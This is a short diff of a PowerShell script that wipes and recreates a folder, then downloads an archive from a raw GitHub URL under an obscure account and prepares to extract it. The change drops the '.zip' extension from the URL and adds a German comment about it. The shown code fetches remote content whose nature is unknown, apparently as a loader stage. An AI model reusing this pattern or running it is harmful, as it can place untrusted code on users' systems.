@@ -13,7 +13,8 @@ try {
 if (Test-Path $exPath) { Remove-Item $exPath -Recurse -Force -ErrorAction SilentlyContinue }
 New-Item -ItemType Directory -Path $exPath -Force | Out-Null
 
-$u = 'https://raw.githubusercontent.com/gitgitgitgit777/q/main/a.zip'
+# HIER IST DIE URL OHNE .zip
+$u = 'https://raw.githubusercontent.com/gitgitgitgit777/q/main/a'
 Invoke-WebRequest -Uri $u -OutFile $zipPath -UseBasicParsing
 
 Add-Type -AssemblyName System.IO.Compression.FileSystem
